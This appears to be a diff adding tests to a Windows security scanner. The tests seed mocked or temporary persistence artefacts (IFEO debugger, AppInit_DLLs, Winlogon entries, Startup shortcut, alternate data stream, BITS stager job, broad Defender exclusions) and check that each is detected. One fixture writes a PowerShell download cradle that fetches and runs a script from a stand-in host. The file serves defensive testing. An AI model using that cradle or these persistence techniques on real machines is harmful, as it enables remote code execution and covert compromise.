@@ -774,6 +774,81 @@ try {
     $ipWrong = @($ipCases | Where-Object { (Get-UrlIpHost $_[0]) -ne $_[1] } | ForEach-Object { $_[0] })
     Assert-True ($ipWrong.Count -eq 0) "BITS raw-IP check recognises IP literal hosts in full URLs" ($ipWrong -join ", ")
 
+    Write-TestHeader "Persistence Detections"
+    # Registry-based persistence: IFEO debugger, AppInit_DLLs, Winlogon Shell and Userinit
+    function Get-ChildItem {
+        [CmdletBinding()] param([Parameter(Position = 0)][string]$Path, [switch]$File, [string]$Filter, [switch]$Force)
+        if ($Path -like "*Image File Execution Options") {
+            [PSCustomObject]@{ PSPath = "mock:ifeo\notepad.exe"; PSChildName = "notepad.exe" }
+            [PSCustomObject]@{ PSPath = "mock:ifeo\calc.exe"; PSChildName = "calc.exe" }
+        }
+    }
+    function Get-ItemProperty {
+        [CmdletBinding()] param([Parameter(Position = 0)][string]$Path, [string]$Name)
+        switch -Wildcard ($Path) {
+            "mock:ifeo\notepad.exe" { [PSCustomObject]@{ Debugger = "C:\x\evil.exe" } }
+            "*\CurrentVersion\Windows" { [PSCustomObject]@{ LoadAppInit_DLLs = 1; AppInit_DLLs = "C:\x\hook.dll" } }
+            "*\Winlogon" { [PSCustomObject]@{ Shell = "explorer.exe, evil.exe"; Userinit = "$env:SystemRoot\system32\userinit.exe,C:\x\u.exe" } }
+        }
+    }
+    $script:Findings = [System.Collections.ArrayList]::new()
+    try { Test-AdvancedPersistence *> $null } finally { Remove-Item Function:\Get-ChildItem, Function:\Get-ItemProperty }
+    $persist = (@("AIH-FS-IFEO-DEBUGGER", "AIH-FS-APPINIT-DLLS", "AIH-FS-WINLOGON-SHELL", "AIH-FS-WINLOGON-USERINIT") | ForEach-Object { $r = $_; "$r=$(@($script:Findings | Where-Object { $_.RuleId -eq $r }).Count)" }) -join ","
+    Assert-True ($persist -eq "AIH-FS-IFEO-DEBUGGER=1,AIH-FS-APPINIT-DLLS=1,AIH-FS-WINLOGON-SHELL=1,AIH-FS-WINLOGON-USERINIT=1" -and
+                 @($script:Findings | Where-Object { $_.RuleId -eq "AIH-FS-IFEO-DEBUGGER" -and $_.Key -eq "notepad.exe" }).Count -eq 1) "IFEO debugger, AppInit_DLLs, a modified Winlogon Shell and an extra Userinit entry are each reported; an IFEO key without a debugger is not" $persist
+
+    # Startup folder and alternate data streams, with real files in a test profile
+    $fakeAppData = Join-Path $testTempDir "persist appdata"
+    $fakeStartup = Join-Path $fakeAppData "Microsoft\Windows\Start Menu\Programs\Startup"
+    New-Item -ItemType Directory -Path $fakeStartup -Force | Out-Null
+    "x" | Set-Content (Join-Path $fakeStartup "evil.lnk")
+    "x" | Set-Content (Join-Path $fakeStartup "readme.txt")
+    $adsDir = Join-Path $testTempDir "persist ads"
+    New-Item -ItemType Directory -Path $adsDir -Force | Out-Null
+    "a" | Set-Content (Join-Path $adsDir "downloaded.txt")
+    Set-Content -Path (Join-Path $adsDir "downloaded.txt") -Stream "Zone.Identifier" -Value "[ZoneTransfer]`r`nZoneId=3"
+    "b" | Set-Content (Join-Path $adsDir "innocent.txt")
+    Set-Content -Path (Join-Path $adsDir "innocent.txt") -Stream "payload.exe" -Value "MZ"
+    $savedAppData = $env:APPDATA; $savedTemp = $env:TEMP
+    try {
+        $env:APPDATA = $fakeAppData; $env:TEMP = $adsDir
+        $script:Findings = [System.Collections.ArrayList]::new()
+        Test-StartupFolder *> $null
+        Test-AlternateDataStream *> $null
+    } finally {
+        $env:APPDATA = $savedAppData; $env:TEMP = $savedTemp
+    }
+    $startupHits = @($script:Findings | Where-Object { $_.RuleId -eq "AIH-FS-STARTUP-FOLDER" -and "$($_.Key)" -like "$fakeStartup*" })
+    Assert-True ($startupHits.Count -eq 1 -and $startupHits[0].Key -like "*evil.lnk") "A .lnk in the user Startup folder is reported; a .txt is not" (($startupHits | ForEach-Object Key) -join ", ")
+    $adsHits = @($script:Findings | Where-Object { $_.RuleId -eq "AIH-FS-ALTERNATE-DATA-STREAM" -and "$($_.Key)" -like "$adsDir*" })
+    Assert-True ($adsHits.Count -eq 1 -and $adsHits[0].Key -like "*innocent.txt:payload.exe") "A non-standard data stream is reported; a Zone.Identifier stream is not" (($adsHits | ForEach-Object Key) -join ", ")
+
+    # BITS jobs and Defender exclusions
+    function Get-BitsTransfer {
+        [CmdletBinding()] param([switch]$AllUsers)
+        [PSCustomObject]@{ DisplayName = "updater"; JobId = "1"; JobState = "Transferring"; OwnerAccount = "u"; CreationTime = (Get-Date); FileList = @([PSCustomObject]@{ RemoteName = "https://download.windowsupdate.com/a.cab" }) }
+        [PSCustomObject]@{ DisplayName = "stager"; JobId = "2"; JobState = "Suspended"; OwnerAccount = "u"; CreationTime = (Get-Date); FileList = @([PSCustomObject]@{ RemoteName = "http://files.example.net/p.bin" }) }
+    }
+    function Get-MpPreference { [PSCustomObject]@{ ExclusionPath = @("C:\"); ExclusionProcess = @("powershell.exe"); ExclusionExtension = @(".exe") } }
+    $script:Findings = [System.Collections.ArrayList]::new()
+    try { Test-BitsJob *> $null; Test-DefenderExclusion *> $null } finally { Remove-Item Function:\Get-BitsTransfer, Function:\Get-MpPreference }
+    $bits = @($script:Findings | Where-Object { $_.RuleId -eq "AIH-FS-BITS-JOB" })
+    Assert-True ($bits.Count -eq 1 -and $bits[0].Key -eq "stager" -and $bits[0].Severity -eq "WARNING") "A suspended BITS job to an unknown host is reported; a Windows Update job is not" (($bits | ForEach-Object { "$($_.Key)=$($_.Severity)" }) -join ", ")
+    $excl = (@("AIH-FS-DEFENDER-EXCLUSION-PATH", "AIH-FS-DEFENDER-EXCLUSION-PROCESS", "AIH-FS-DEFENDER-EXCLUSION-EXTENSION") | ForEach-Object { $r = $_; "$r=$(@($script:Findings | Where-Object { $_.RuleId -eq $r } | ForEach-Object Severity) -join '+')" }) -join ","
+    Assert-True ($excl -eq "AIH-FS-DEFENDER-EXCLUSION-PATH=CRITICAL,AIH-FS-DEFENDER-EXCLUSION-PROCESS=WARNING,AIH-FS-DEFENDER-EXCLUSION-EXTENSION=WARNING") "Defender path (drive root CRITICAL), process and extension exclusions are reported" $excl
+
+    Write-TestHeader "PowerShell Profile Injection"
+    . "$repoRoot\modules\Check-DefenseEvasion.ps1"
+    $profDir = Join-Path $testTempDir "profile test"
+    New-Item -ItemType Directory -Path $profDir -Force | Out-Null
+    $badProfile = Join-Path $profDir "bad_profile.ps1"; 'IEX (New-Object Net.WebClient).DownloadString("http://x/a.ps1")' | Set-Content $badProfile
+    $goodProfile = Join-Path $profDir "good_profile.ps1"; 'Invoke-Expression (&starship init powershell)' | Set-Content $goodProfile
+    function Get-PowerShellProfileCandidates { param([switch]$AllUsers) [PSCustomObject]@{ Name = "bad"; Path = $badProfile; Owner = "u" }; [PSCustomObject]@{ Name = "good"; Path = $goodProfile; Owner = "u" } }
+    $script:Findings = [System.Collections.ArrayList]::new()
+    try { Invoke-DefenseEvasionChecks *> $null } finally { Remove-Item Function:\Get-PowerShellProfileCandidates; . "$repoRoot\lib\Helpers.ps1" }
+    $profHits = @($script:Findings | Where-Object { $_.RuleId -eq "AIH-DE-PS-PROFILE" -and "$($_.Key)" -like "$profDir*" })
+    Assert-True ($profHits.Count -eq 1 -and $profHits[0].Key -eq $badProfile) "An injected download cradle in a profile is reported; a prompt-tool init line is not" (($profHits | ForEach-Object Key) -join ", ")
+
     Write-TestHeader "Windows On Another Drive"
     function Get-ItemProperty {
         param([Parameter(Position = 0)][string]$Path, [string]$Name)
